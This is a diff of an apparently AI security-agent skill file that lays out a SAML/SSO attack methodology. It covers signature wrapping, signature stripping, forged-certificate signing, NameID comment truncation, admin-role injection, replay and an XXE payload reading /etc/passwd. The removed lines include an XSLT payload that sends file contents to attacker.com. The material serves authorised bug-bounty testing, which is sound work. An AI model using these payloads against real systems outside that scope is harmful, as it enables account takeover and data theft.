@@ -132,255 +132,320 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 - **Execution mode**: If the user has a declared scope in openswarm (`findings_init()`), you may compose commands for the user to run.
 
 ## Skill Methodology (Inlined)
+## Crown Jewel Targets
 
-## 20. SAML / SSO ATTACKS
-> SSO bugs frequently pay High–Critical. XML parsers are notoriously inconsistent.
+SAML 2.0 is an XML-based federated identity protocol. An **Identity Provider (IdP)** authenticates the user and issues an *Assertion* (claims: Subject NameID, attributes, roles, auth context); a **Service Provider (SP)** consumes that assertion at its **AssertionConsumerService (ACS)** endpoint to open a local session. The `SAMLResponse` is base64-encoded XML whose only trust anchor is the XML Digital Signature (XMLDSig) over the Response and/or Assertion. Because the asserted identity *is* the account (JIT provisioning maps NameID/email to local users, and role attributes map to admin groups), every attack family here is an **authentication bypass = account takeover**, and with an injected admin role attribute, **full admin escalation**.
 
-### Attack Surface
+**Highest-value chains:**
+- **XML Signature Wrapping (XSW, XSW1–XSW8)** — keep the cryptographically-valid signature over a legit element but re-structure the document so business logic consumes a *forged* duplicate (`admin` NameID). Signature validates; the app reads the attacker's copy (Critical)
+- **Signature stripping / missing verification** — SP accepts unsigned assertions (fail-open default, empty IdP-cert config, or a code path that never calls the validator) (Critical)
+- **Certificate / key confusion** — SP trusts document-embedded `KeyInfo`, so attacker signs with their own key and embeds their own cert (Critical)
+- **NameID / attribute manipulation & comment injection** — canonicalization strips comments before signing, so `john<!--x-->_doe` signs as `john` but a buggy DOM-traversal extracts `john` → truncate a NameID into a victim's (Critical)
+- **Recipient / audience confusion** — missing `Recipient`/`AudienceRestriction` checks allow a response minted for SP-A to be replayed at SP-B (High)
+- **Replay** — no consumed-assertion-ID caching → re-POST a captured `SAMLResponse` days later (High)
+- **Admin role injection via AttributeStatement** — with JIT provisioning, an injected `<saml:Attribute>` claiming `role=admin` provisions an admin account (the pay-off step for any signature bypass; Critical)
+- **XSLT / canonicalization / parser-differential abuse** — digest↔signature link broken via Void Canonicalization (empty-string digest), transform injection, or REXML-vs-Nokogiri disagreement (Critical)
+- **IdP-initiated / unsolicited flow abuse** — no `InResponseTo` → drive the flow without a request binding (High)
+
+**Asset types that pay most:**
+- Corporate SSO login flows (Uber, GitHub, GitLab, Rocket.Chat, HackerOne SAML endpoints)
+- SPs at `/saml`, `/saml/acs`, `/saml/login`, `/users/auth/saml/callback`, ADFS `/adfs/ls`
+- SPs with JIT provisioning and default `Owner`/admin membership roles
+- Libraries: ruby-saml, python-saml, node-saml/passport-saml, crewjam/saml, go-saml, samlify, SimpleSAMLphp, Keycloak, Shibboleth/openSAML
+
+---
+
+## Attack Surface Signals
+
+```
+/saml, /saml/login, /saml/acs, /saml/sso, /saml/metadata
+/Shibboleth.sso, /Shibboleth.sso/SAML2/POST
+/sso/saml/, /simplesaml/saml2/idp/SSOService.php
+/users/auth/saml/callback, /users/saml/sign_in
+/adfs/ls, /adfs/services/trust, /broker/saml/endpoint, /_saml/validate
+Base64 SAMLResponse POST bodies to ACS endpoints
+SAMLResponse beginning with XML (<samlp:Response ...) after base64 -d
+Federation metadata endpoints (attacker-usable SIGNED seed docs):
+  /federationmetadata/2007-06/federationmetadata.xml (Azure AD), GetFederationMetadata (ADFS)
+```
+
+**Error / fingerprint signals:**
+```
+SAML authentication failed / Invalid SAML response (hard reject — keep probing)
+InResponseTo mismatch, Signature validation failed (verify path alive)
+XML parse error, xslt error, "document is empty", c14n errors (canonicalization quirks)
+302 redirect to app with a session cookie set (ACCEPT — the oracle)
+```
+
+**Behavioral signals:**
+- Re-POSTing the same SAMLResponse twice both succeed (no replay cache)
+- Removing `<ds:Signature>` changes the error (signature enforcement probed)
+- Editing NameID to a victim and getting their session (no binding / comment truncation)
+- `_session` cookie / 302 into the app vs generic error page after a crafted response
+
+---
+
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Capture a genuine SAMLResponse and map the flow
+
 ```bash
-# Find SAML endpoints
-cat $RECON_BASE/$TARGET/urls.txt | grep -iE "saml|sso|login.*redirect|oauth|idp|sp"
-# Key endpoints: /saml/acs (assertion consumer service), /sso/saml, /auth/saml/callback
-
-# Google dorks for SAML surfaces
-inurl:"/saml2?SAMLRequest="
-inurl:"/simplesaml/module.php/core/loginuserpass.php?AuthState="
-inurl:"simplesaml/saml2/idp"
-
-# Burp search to find b64 SAML in traffic
-#  PHNhbWx -> base64decode -> '<saml'
-#  PD94bWw -> base64decode -> '<?xml'
+# Capture the ACS POST body (SAMLResponse + RelayState) in Burp. Decode:
+echo "$SAML" | base64 -d
+# If it starts with garbage, it's DEFLATE-compressed:
+echo "$SAML" | base64 -d | python3 -c "import sys,zlib; print(zlib.decompress(sys.stdin.buffer.read(), -15).decode())"
 ```
 
-### Attack 1: XML Signature Wrapping (XSW)
-```xml
-<!-- BEFORE: valid assertion by user@company.com -->
-<saml:Response>
-  <saml:Assertion ID="legit">
-    <NameID>user@company.com</NameID>
-    <ds:Signature><!-- Valid, covers ID=legit --></ds:Signature>
-  </saml:Assertion>
-</saml:Response>
+### Phase 2 — Baseline the ACS oracle
 
-<!-- AFTER: inject evil assertion. Signature still validates (covers #legit).
-     App processes the FIRST assertion found = evil. -->
-<saml:Response>
-  <saml:Assertion ID="evil">
-    <NameID>admin@company.com</NameID>  <!-- Attacker-controlled -->
-  </saml:Assertion>
-  <saml:Assertion ID="legit">
-    <NameID>user@company.com</NameID>
-    <ds:Signature><!-- Valid --></ds:Signature>
-  </saml:Assertion>
-</saml:Response>
-```
-
-**XSW variants (choose the right one per target library):**
-```
-XSW #1 — clone entire Response, insert original Signature as child of cloned Response.
-          Parser validates Signature on original, but uses topmost Response element.
-XSW #2 — same as #1 but uses a detached Signature instead of enveloping.
-XSW #3 — clone Assertion (not Response), insert as first child of root Response element.
-XSW #4 — clone Assertion, original Assertion becomes child of the cloned Assertion.
-XSW #5 — cloned Assertion wraps the Signature, which in turn wraps the original Assertion.
-XSW #6 — same position as #5 but nesting arrangement differs.
-XSW #7 — clone Assertion inside an `<Extensions>` child element (bypasses OpenSAML schema validation).
-XSW #8 — use a less-restrictive XML element (not Extensions) as the wrapper.
-```
-Try all 8 via SAMLRaider's "Apply XSW" button; change the top (malicious) assertion NameID to the victim account.
-
-### Attack 2: Comment Injection in NameID
-```xml
-<!-- XML strips comments before passing to app -->
-<NameID>admin<!---->@company.com</NameID>
-<!-- Signature computed over: "admin@company.com" (with comment) -->
-<!-- App receives: "admin@company.com" (comment stripped) -->
-<!-- Works when signer and processor handle comments differently -->
-```
-
-**Variant II — registration-time injection:**
-```
-1. Register a new account on the SP with NameID = "admin@company.com<!--comment-->"
-2. SP stores the NameID (with comment) in its user database
-3. Some downstream systems strip the comment when rendering/processing
-4. Your account may get admin privileges
-```
-The comment can also go at the end: `admin@company.com<!--comment-->@evil.com` — the SP sees `admin@company.com` while the signature validates over the full string.
-
-### Attack 3: Signature Stripping
-```
-1. Decode SAMLResponse: echo "BASE64" | base64 -d | xmllint --format - > saml.xml
-2. Delete the entire <Signature> element
-3. Change NameID to admin@company.com
-4. Re-encode: cat saml.xml | gzip | base64 -w0 (or just base64 -w0)
-5. Submit — if server doesn't verify signature presence = admin ATO
-```
-
-### Attack 4: XXE in SAML Assertion
-```xml
-<?xml version="1.0"?>
-<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
-<saml:Assertion>
-  <NameID>&xxe;</NameID>
-</saml:Assertion>
-```
-
-### Attack 5: NameID Manipulation
-```
-Test these NameID values:
-- admin@company.com (generic admin)
-- administrator@company.com
-- support@target.com
-- Any email found in disclosed reports for this program
-- ${7*7} (SSTI if NameID gets rendered in a template)
-```
-
-### Attack 6: Certificate Faking
-```
-1. Intercept SAML Response in SAMLRaider
-2. Click "Send Certificate to SAML Raider Certs"
-3. In Certs tab, highlight the cert → "Save and Self-Sign"
-4. Back in proxy: select self-signed cert from XML Signature dropdown
-5. "Remove Signatures" → then "(Re-)Sign Message" with your cert
-6. If accepted, you can sign arbitrary assertions = full ATO
-```
-
-### Attack 7: Token Recipient Confusion
-Tests whether the SP validates the `Recipient` attribute on `<SubjectConfirmationData>`.
-```
-Prerequisites: Two SPs share the same IdP (or attacker-controlled SP + target SP)
-
-Exploit 1 — cross-SP token reuse:
-  1. Log into Legit-SP (where you have an account), capture SAML token
-  2. Submit the same token to Target-SP
-  3. If Target-SP doesn't validate the Recipient URL, you're authenticated
-
-Exploit 2 — lure victim to attacker's SP:
-  1. Set up S_bad as a federated SP with the same IdP
-  2. Lure victim (target user) to register with S_bad
-  3. Capture victim's SAML token from S_bad
-  4. Submit token to Target-SP → victim's account accessed
-```
-
-### Attack 8: XSLT Transformation in SAML
-XSLT runs BEFORE signature verification in some implementations.
-```xml
-<!-- Inject inside <ds:Transforms> in the SAML assertion -->
-<ds:Signature xmlns:ds="http://www.w3.org/2000/09/xmldsig#">
-  ...
-    <ds:Transforms>
-      <ds:Transform>
-        <xsl:stylesheet xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
-          <xsl:template match="doc">
-            <xsl:variable name="file" select="unparsed-text('/etc/passwd')"/>
-            <xsl:variable name="escaped" select="encode-for-uri($file)"/>
-            <xsl:variable name="attackerUrl" select="'http://attacker.com/'"/>
-            <xsl:variable name="exploitUrl" select="concat($attackerUrl,$escaped)"/>
-            <xsl:value-of select="unparsed-text($exploitUrl)"/>
-          </xsl:template>
-        </xsl:stylesheet>
-      </ds:Transform>
-    </ds:Transforms>
-  ...
-</ds:Signature>
-```
-File-read / SSRF via XSLT — does NOT require a valid signature to succeed.
-
-### Tools
 ```bash
-# SAMLRaider (Burp extension) — automated XSW testing
-# BApp Store → SAMLRaider → intercept SAMLResponse → SAML Raider tab
-
-# Manual workflow:
-echo "BASE64_SAML" | base64 -d > saml.xml
-# Edit saml.xml
-base64 -w0 saml.xml  # Re-encode
-# URL-encode the result before sending as SAMLResponse parameter
+# collect_baseline on the ACS with the REAL response; note status code + resulting session cookie.
+# The oracle: success = SP sets an authenticated session / 302 into the app for the victim/admin
+# identity; failure = generic error page, "SAML authentication failed", or redirect back to IdP.
 ```
 
-### SAML Triage
+### Phase 3 — XML Signature Wrapping sweep
+
+```bash
+# SAML Raider "XSW Attacks" runs all 8 variants automatically. Manually place forged assertions in:
+#   samlp:Extensions, saml:Advice, ds:Object, saml:SubjectConfirmationData, xs:any slots,
+#   and duplicate-Assertion before/after the signed one.
+# XSW positions (Netspi/SAML Raider):
+#   XSW1 append unsigned cloned Response after signed; XSW2 prepend before
+#   XSW3/4 duplicate Assertion before/after; XSW5 change value + append stripped original
+#   XSW6 same, after original signature; XSW7 forged assertion in Extensions; XSW8 in ds:Object
+# Reference PoC (H1 #356284): strip signature → change username → re-embed stripped signed
+# assertion inside <saml:SubjectConfirmationData>, base64, submit.
 ```
-XSW successful        = Critical (ATO any user)
-Sig stripping         = Critical (ATO any user)
-Certificate faking    = Critical (full ATO if accepted)
-Token recipient conf  = Critical (cross-SP account access)
-Comment injection     = High (ATO admin)
-XSLT transformation   = High (file read / SSRF)
-XXE in assertion      = High (file read / SSRF)
-NameID manip          = Medium/High (depends on what NameID maps to)
+
+### Phase 4 — Signature stripping / no-signature checks
+
+```bash
+# Delete <ds:Signature>...</ds:Signature> (and SignedInfo refs) — if a session is minted,
+# signatures aren't enforced. Also test the fail-open defaults:
+#   OpenAM class: isSignatureValid only runs if signed=true (defaults false) → just omit signature
+#   Rocket.Chat class: empty IdP cert field short-circuits verification → unsigned assertions accepted
+```
+
+### Phase 5 — Key confusion / attacker-supplied certificate
+
+```bash
+# Replace the IdP cert in KeyInfo with your own self-signed cert; re-sign with your own key.
+# SAML Raider "Clone Certificate" does this. If accepted, key provenance isn't checked
+# (go-saml xmlsec1-without--enabled-key-data class). OWASP rule: use a static key selector,
+# ignore document KeyInfo entirely.
+```
+
+### Phase 6 — NameID / attribute mutation & comment injection
+
+```bash
+# 1. Edit <saml:NameID>you@x.com</saml:NameID> → victim@x.com, re-submit.
+#    Victim session = no binding.
+# 2. Comment truncation: you<!---->@x.com — canonicalization strips the comment pre-signing,
+#    so the digest is over "you@x.com" but a buggy DOM-traversal returns "you".
+# 3. Admin role injection: add an AttributeStatement claiming an admin/owner/group role
+#    (JIT provisioning maps it to a provisioned admin account).
+```
+
+### Phase 7 — Audience / recipient confusion & replay
+
+```bash
+# Change AudienceRestriction and SubjectConfirmationData Recipient to the OTHER SP's ACS URL;
+# replay the same response at both SPs. Also strip Conditions entirely.
+# Replay: submit the exact same SAMLResponse twice; second should be rejected if
+# InResponseTo/assertion-ID caching exists. IdP-initiated: send with no InResponseTo + empty RelayState.
+```
+
+### Phase 8 — Parser differentials, digest/signature disconnect, XXE, XSLT
+
+```bash
+# ruby-saml parser differential: craft input so REXML and Nokogiri resolve DIFFERENT elements
+# for the same XPath (//ds:Signature, //ds:DigestValue) — CVE-2025-25291/92, CVE-2024-45409.
+# Void Canonicalization: cause c14n to error → Nokogiri returns EMPTY STRING → digest over
+# SHA-256("") = 47DEQpj8HBSa+/TImW+5JCeuQeRkm5NMpJWZG3hSuFU= → reuse a precomputed empty-string sig.
+# XXE: inject <!DOCTYPE Response [<!ENTITY xxe SYSTEM "file:///etc/passwd">]> before base64.
+# XSLT/transform swap: alter Reference/Transforms to run a malicious transform before digest.
+# 11. Test signed federation metadata (Azure AD/ADFS) as the SIGNED SEED document — the
+#     unauthenticated basis for CVE-2024-45409 / CVE-2025-25291/92 account takeovers.
 ```
 
 ---
 
-## Browser-Use Automation
+## Payload & Detection Patterns
 
-SAML/SSO flows are inherently browser-based. Use the headed browser to validate redirect flows, token acceptance, and cross-IdP behavior:
-
-### Validate redirect_uri navigation
-```bash
-openswarm-browser \
-  "Navigate to https://target.com/sso/saml?SAMLRequest=... and follow the \
-   redirect chain. Report the final URL after the SAML assertion is processed. \
-   Check if the browser stayed on the legitimate host or was redirected to an attacker URL."
+**XSW wrap points:**
+```
+XSW1  append unsigned cloned Response AFTER the signed one
+XSW2  prepend unsigned cloned Response BEFORE the signed one
+XSW3/4 duplicate Assertion before/after the signed Assertion
+XSW5  change value in signed Assertion + append signature-stripped original copy at end
+XSW6  same, copy inserted after the original signature
+XSW7  forged unsigned assertion inside samlp:Extensions / saml:Extensions
+XSW8  forged copy inside ds:Object (of the Response-level signature)
+Other: saml:SubjectConfirmationData, saml:Advice, any xs:any extension slot
 ```
 
-### Test SAML assertion replay
-```bash
-openswarm-browser \
-  "Log in via SAML at https://target.com/saml/acs and capture the session cookie. \
-   Then open a new tab and submit the same SAMLResponse again. \
-   Report if a new session is issued (replay accepted) or if the assertion is rejected."
+**NameID / attribute payloads:**
+```
+<saml:NameID>victim@x.com</saml:NameID>            (identity swap)
+you<!---->@x.com                                   (comment truncation → "you")
+<saml:Attribute Name="role"><saml:AttributeValue>admin</saml:AttributeValue></saml:Attribute>
 ```
 
-### Test signature stripping
-```bash
-openswarm-browser \
-  "Capture a valid SAMLResponse from https://target.com/saml/acs. \
-   Modify it by removing the ds:Signature element, changing the NameID to admin@target.com, \
-   and re-encode as base64. Submit the modified assertion. \
-   Report if the server accepts the unsigned assertion."
+**XXE payload:**
+```
+<!DOCTYPE Response [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
 ```
 
-### Test certificate faking
-```bash
-openswarm-browser \
-  "Log into https://target.com/saml/acs with a valid account. \
-   Capture the SAMLResponse, extract the X.509 certificate, generate a new \
-   self-signed cert with the same Subject/Issuer, and re-sign the assertion. \
-   Submit the re-signed assertion. Report if it's accepted."
+**Detection responses:**
+```
+# Confirmed XSW / no-sig / key-confusion / mutation:
+crafted response → SP sets authenticated session cookie for the VICTIM/ADMIN identity,
+or provisions a new account with attacker-chosen role (302 into app).
+
+# Confirmed replay:
+exact same SAMLResponse re-submitted and accepted twice (no InResponseTo/ID caching).
+
+# Confirmed parser differential / Void Canonicalization:
+response that triggers the REXML-vs-Nokogiri element disagreement or an empty-string digest
+is accepted → session for the attacker-chosen identity.
+
+# FAILED (not a finding): an error page after an XSW/mutation attempt.
 ```
 
-### Test XSLT injection
-```bash
-openswarm-browser \
-  "Capture a SAMLResponse from https://target.com/saml/acs. \
-   Insert the XSLT stylesheet payload inside <ds:Transforms> (before signature \
-   verification). Submit the modified assertion. Report if the server makes an \
-   outbound request to attacker.com or leaks file contents in the response."
-```
+**Oracle rules:** 1) capture and baseline the real response first; 2) success = victim/admin session or attacker-chosen-role provisioning, never "error message changed"; 3) two consecutive acceptances of the same crafted response = reproduction; 4) an error page is a failed attempt, not a finding.
 
-> **Note:** The headed browser runs on `DISPLAY=:0`. For headless execution, set `DISPLAY=:99` or use Xvfb.
+---
+
+## Common Root Causes
+
+1. **Signature verification and business-logic consumption are different code paths** — the code that verifies the XMLDSig and the code that reads NameID/attributes disagree about *which* element is the real one (XSW, parser differentials; CVE-2022-39300, CVE-2022-41912, CVE-2024-45409, CVE-2025-25291/92, CVE-2025-23369, CVE-2026-58066).
+2. **Fail-open verification defaults** — `signed` flag defaults to false (CVE-2023-37471), empty IdP-cert field short-circuits the check (CVE-2026-46423), or a code path never calls the validator at all (H1 #223014 class).
+3. **Document-`KeyInfo` trust** — SP trusts a key embedded in the document rather than a static configured key selector (CVE-2023-48703).
+4. **Comment / canonicalization mishandling** — DOM-traversal truncates at comments that canonicalization stripped pre-signing, so NameID can be truncated into a victim's (CVE-2017-11427/28/29/30, CVE-2018-0489, CVE-2018-5387, CVE-2018-7340).
+5. **Missing recipient/audience binding and replay caching** — no `AudienceRestriction`/Recipient check (CVE-2022-23600), no consumed-assertion-ID cache (H1 #888930), weak `InResponseTo` correlation (CVE-2026-49284).
+6. **Digest/signature two-pass disconnect** — canonicalization errors, XSLT transforms, and Void Canonicalization break the digest↔signature binding (empty-string digest).
+7. **Unsolicited / IdP-initiated assertion acceptance** — ACS accepts a fresh assertion with no `InResponseTo`, bypassing request-binding checks.
+
+---
+
+## Bypass Techniques
+
+- **XSW re-wrapping** — move the signed assertion into a schema-allowed extension point (`saml:SubjectConfirmationData`, `saml:Advice`, `saml:Extensions`, `ds:Object`) and add a forged duplicate where the app looks.
+- **Signature stripping** — delete the entire `<ds:Signature>` block; test the fail-open defaults (omitted signature + `signed=false`, empty cert field).
+- **Comment injection** — insert `<!--x-->` into a NameID you legitimately control to truncate it into a victim's (`john_doe`→`john`); "just changing seven characters".
+- **Attacker-supplied cert** — self-sign the assertion and embed your own key in `KeyInfo`; also test whether the SP shells to `xmlsec1` without key-data restrictions.
+- **Parser-differential crafting** — feed documents where REXML and Nokogiri (or libxml2 vs a DOM walk) resolve different elements for the same XPath; smuggle forged `DigestValue` into `samlp:Extensions` for the doc-wide `//ds:DigestValue` lookup.
+- **Void Canonicalization** — trigger a c14n error to get the empty-string digest and reuse a precomputed empty-string signature, or force an exception to skip hash checks.
+- **Recipient/audience swapping** — point `Recipient`/`AudienceRestriction` at a second SP and replay; strip `Conditions` entirely.
+- **Signed metadata as seed** — use any signed federation-metadata XML (Azure AD/ADFS/PingFederate) as the trusted signature seed for a wrapped/forged assertion.
+- **`InResponseTo` / IdP-selection bypass** — combine an unsigned `Response/InResponseTo` with a signed assertion lacking its own `InResponseTo` (CVE-2026-49284).
+
+---
+
+## Gate 0 Validation
+
+Before reporting, you must demonstrate ONE of these on a LIVE SP with a full request→response pair, reproduced more than once:
+
+1. **A valid victim/admin session or role escalation** obtained by submitting a crafted/modified `SAMLResponse` — e.g. `NameID` changed to the victim/`admin`, or an injected `AttributeStatement` with an admin/owner role that JIT-provisions an elevated account.
+2. **Capture the raw request→response pair**: `POST <acs> HTTP/1.1` with the base64 `SAMLResponse`/`RelayState`, and the resulting response (302 + `Set-Cookie` session, or the provisioned-account page) proving the victim identity was accepted.
+3. **Reproduced twice** (two independent submissions, ideally across a session boundary) to rule out races/flukes.
+4. For assertions that reach an IdP: one legitimately-issued signed assertion from the real IdP may be used as the wrap/signature seed (standard XSW model, still exploitable) — but the *submitted* assertion must be attacker-crafted, not a re-forward of an untouched victim assertion, and the resulting session must be for an identity the attacker did not legitimately possess.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- A `SAMLResponse` you can decode and re-encode (decode-only is not a finding)
+- Replays or mutations that produce only an error page
+- Signing the assertion with your own key where the SP's key-provenance gap can't be demonstrated on the live SP (only reportable if the live SP accepts it and mints a session)
+- Version strings, library banners, or advisory citations without a working, reproduced session
+
+Severity guide: SAML auth bypass with admin provisioning (Critical, CVSS 9.8/10.0); victim-session impersonation (High 8.1); replay/audience confusion without identity swap (Medium 5.3); `InResponseTo`-gap DoS (Medium 5.3).
+
+---
+
+## Real Impact Examples
+
+**Scenario A — Uber SAML verification bypass on internal chat (H1 #223014).** An internal Uber UChat app bypassed OneLogin authentication via improper SAML verification, granting unauthorized access to internal chats — SP-side verification bypass, internal-app account takeover. Lesson: SAML gaps surface on internal tools first; test every SAML front door.
+
+**Scenario B — GitLab ruby-saml XPath bypass (H1 #2682551, CVE-2024-45409).** The library used `REXML::XPath.first(ref, "//ds:DigestValue")` — a document-wide digest lookup instead of one scoped to `SignedInfo`. A forged `DigestValue` (of the attacker's modified assertion) was smuggled into `samlp:Extensions`, the NameID changed to the victim, and the library reported the whole response as validly signed — demonstrated using publicly available Azure AD/ADFS federation metadata as the signed seed, unauthenticated account takeover including GitLab admin. Lesson: any valid signed XML (even public metadata) can seed a parser-differential bypass.
+
+**Scenario C — GitHub Enterprise SAML signature bypass (H1 #2579939, CVE-2024-4985/9487).** A SAML signature-verification bypass on the encrypted-assertions path let an attacker forge a response to provision/gain a site-admin account with no prior auth (CVSS 10.0/9.5). Lesson: encrypted-assertions paths and their duplicated-document handling are prime XSW territory.
+
+**Scenario D — Rocket.Chat XSW: signature valid but unbound (H1 #3827674, CVE-2026-58066).** Rocket.Chat verified the signature cryptographically but never bound it to the `samlp:Response`/`saml:Assertion` actually processed; a wrapped document carrying forged identity attributes alongside any valid IdP-signed node logged the attacker in as an arbitrary user, including admins. Lesson: "signature verified" and "signature bound to the consumed element" are two different requirements.
+
+**Scenario E — samlify signature wrapping (H1 #356284).** A full XSW: strip `<ds:Signature>`, change the username (`user@esaml2.com`→`admin@esaml2.com`), re-wrap the signed original inside `SubjectConfirmationData`; the SP silently accepted the wrapped assertion (only two-NameID ambiguity stopped it). Lesson: the canonical XSW re-wrap pattern is library-wide.
+
+**Scenario F — OpenAM fail-open signature check (CVE-2023-37471).** `isSignatureValid` only ran `if (response.isSigned())` and `signed` defaulted to false — omit the signature entirely and forge a session cookie (`iPlanetDirectoryPro`) as any user including admin. Lesson: probe the "no signature at all" request before any crypto attack.
+
+---
+
+## Disclosed Report Citations
+
+Distilled from 11 verified public HackerOne SAML disclosures and 27 verified CVEs (all confirmed against HackerOne report text, NVD, GitHub Advisory, or CERT/CC advisory). Coverage: **11 cited-by-ID + 27 CVEs + 0 fabricated**. Excluded as unverifiable/out-of-scope: CVE-2018-10001, CVE-2019-12100, GMS-2021-103, #2798380 (partial), #812064/#1049375 (bodies not retrievable).
+
+**HackerOne reports:**
+- **#223014** — Uber: SAML authentication bypass on `uchat.uberinternal.com` — improper verification bypasses OneLogin auth on internal chat (Root Cause 2).
+- **#356284** — samlify (Node.js): signature wrapping — strip sig, change username, re-wrap signed assertion in `SubjectConfirmationData` (Root Cause 1).
+- **#812064 / #1049375** — Rocket.Chat: SAML authentication bypass (Mar/Dec 2020; corresponds to CVE-2020-29594, CVSS 9.8).
+- **#888930** — HackerOne (self-report): SAML Response reuse — captured/replayed response accepted at `/users/saml/auth`, no one-time-use tracking (Root Cause 5).
+- **#2101076** — HackerOne: SAML signup domain-enforcement bypass via trailing control characters (`email%0d%0a`) → unauthorized access to HackerOne PullRequest org source code (Root Cause 5/7).
+- **#2579939** — GitHub: SAML signature-verification bypass (encrypted-assertions path) → provision site-admin (Root Cause 1; CVE-2024-4985/9487).
+- **#2682551** — GitLab: SAML bypass via incorrect XPath — document-wide `//ds:DigestValue`; signed public federation metadata as seed → login as any user incl. admin (Root Cause 1; CVE-2024-45409).
+- **#2851261** — GitLab: SAML 2FA bypass via improper XPath — forged `AuthnStatement` outside the signed `Assertion` claiming `CertificateProtectedTransport` (Root Cause 1; CVE-2024-12093).
+- **#2798380** — HackerOne: supports accounts org takeover — email-verification-bot + SAML-gating bypass (primary mechanism is email-bot flaw; SAML downstream).
+- **#3827674** — Rocket.Chat: SAML XML Signature Wrapping — signature verified but never bound to the processed assertion → login as arbitrary user incl. admin (Root Cause 1; CVE-2026-58066).
+
+**CVEs:**
+- **CVE-2017-11427 / 11428 / 11429 / 11430 / CVE-2018-0489 / CVE-2018-5387 / CVE-2018-7340** — OneLogin python-saml / ruby-saml / Clever saml2-js / OmniAuth-SAML / Shibboleth XMLTooling / Wizkunde SAMLBase / Duo NG: comment/canonicalization NameID truncation → auth bypass (Duo family).
+- **CVE-2020-27846** — crewjam/saml (Go): XML round-trip lets a crafted doc bypass XMLDSig validation entirely (unsigned doc appears signed). 9.8; also Grafana Enterprise.
+- **CVE-2020-29594** — Rocket.Chat "mishandles SAML login". 9.8.
+- **CVE-2022-23600** — Fleet: missing audience/`Recipient` verification → cross-SP reuse.
+- **CVE-2022-39300** — node-saml/passport-saml: signature wrapping — any IdP-signed XML element can bypass SAML auth.
+- **CVE-2022-41912** — crewjam/saml < 0.4.9: auth bypass with multiple Assertion elements (XSW via duplicate assertions). Critical.
+- **CVE-2023-37471** — OpenAM ≤ 14.7.2: signature check runs only when `signed=true` (defaults false) → omit signature, forge session as any user incl. admin.
+- **CVE-2023-48703** — go-saml: `xmlsec1` without `--enabled-key-data` → self-signed assertions with embedded key accepted.
+- **CVE-2024-45409** — ruby-saml ≤ 1.16.0: XPath selects forged digest outside `SignedInfo`; any signed doc (incl. public metadata) → login as arbitrary user. 9.8.
+- **CVE-2024-4985** — GHES: SAML + encrypted-assertions auth bypass → site-admin, no prior auth. CVSS 10.0.
+- **CVE-2024-9487** — GHES: variant — signature validated over duplicated (decrypted) doc while signed node consumed. 9.5.
+- **CVE-2024-12093** — GitLab: improper XPath validation lets modified SAML response bypass 2FA (H1 #2851261).
+- **CVE-2025-23369** — GHES: libxml2 quirks → authenticated user spoofs signatures for other internal accounts. 7.6.
+- **CVE-2025-25291 / 25292** — ruby-saml ≤ 1.17.0: REXML-vs-Nokogiri parser-differential auth bypasses. Fixed 1.18.0.
+- **CVE-2025-27773** — SimpleSAMLphp saml2: HTTP-Redirect binding signature confusion → unsigned message accepted. 8.6.
+- **CVE-2025-66475** — SimpleSAMLphp/xmlseclibs: libxml2 signature bypass → fabricated response accepted.
+- **CVE-2026-1190** — Keycloak SAML brokering: `NotOnOrAfter` in `SubjectConfirmationData` not checked → replay-window widening DoS.
+- **CVE-2026-49284** — SimpleSAMLphp: ACS doesn't enforce expected IdP when unsigned `Response/InResponseTo` combines with signed assertion lacking its own `InResponseTo` — cross-IdP binding.
+- **CVE-2026-58066** — Rocket.Chat < 8.7.0: signature verified but never bound to processed response → XSW auth bypass (H1 #3827674). 9.8.
+- **CVE-2026-46423** — Rocket.Chat: `verifySignatures` early-returns on empty IdP-cert field (shipped default) → unsigned/attacker assertions accepted. 9.3.
+
+**Excluded (unverifiable / out of scope):**
+- **CVE-2018-10001** — FFmpeg OOB read, not SAML.
+- **CVE-2019-12100** — Dovecot, not SAML.
+- **GMS-2021-103 (gosaml2/goxmldsig)** — real advisory but no assignable CVE found; cited only as context.
+- **#2798380** — included as verified but primary mechanism is an email-verification-bot flaw; SAML is the downstream consequence (SAML-ness partial).
+- **#812064 / #1049375** — pages exist/disclosed but full bodies not retrievable this session; backed by CVE-2020-29594.
+- **CVE-2017-11429 / 11430 / CVE-2018-5387** — verified via CERT VU#475445/OSG write-ups; no separate NVD page re-checked (detail limited to shared root cause).
+
+---
 
 ## Validation Subagent
 
 Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
 
-1. Pass all evidence (URL, parameters, request/response, payload) to the subagent.
-2. The subagent must independently reproduce the PoC — not just restate the hypothesis.
-3. **Always use headed browser for SAML flow validation** — SSO redirect flows cannot be fully tested with curl/Burp alone. The browser preserves IdP cookies, follows redirects, and executes JavaScript that server-side testing misses.
-4. If blind/OOB is required, the subagent must start an interactsh listener and demonstrate out-of-band callback before the finding is logged.
-5. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+1. Pass all evidence (endpoint, crafted base64 `SAMLResponse`, request→response pairs, oracle observations) to the subagent.
+2. The subagent must independently **craft and re-submit** the response to the live SP and confirm the victim/admin session or role escalation — not restate the hypothesis.
+3. For replay/audience-confusion variants, the subagent must reproduce the cross-SP or second-submission acceptance independently.
+4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
 
-This gate prevents false positives, hallucinated impact, and non-reproducible findings from entering the report.
+This gate prevents "error page after an XSW attempt" and decode-only false positives from entering the report.
 
 ## Related Skills & Chains
 
-- **`hunt-ato`** — SAML XSW with absent audience-restriction validation is the canonical SP-impersonation-of-admin chain. Chain primitive: XSW1 attack relocates signed assertion to a secondary position + injects evil assertion with `NameID=admin@target.com` in primary position + SP processes first assertion (the evil one) + SP doesn't validate `<AudienceRestriction>` so an assertion intended for IdP-A is accepted by SP-B → admin ATO across federated tenant boundary.
-- **`hunt-auth-bypass`** — SAML signature-stripping is the textbook auth-bypass pattern; this skill provides the SAML mechanics, hunt-auth-bypass provides the broader bypass-discipline. Chain primitive: capture valid SAMLResponse → regex-strip `<ds:Signature>` element entirely → modify `<NameID>` to admin → re-encode base64 → POST to `/saml/acs` → SP wantAssertionsSigned=false silently accepts → admin session issued without any cryptographic challenge.
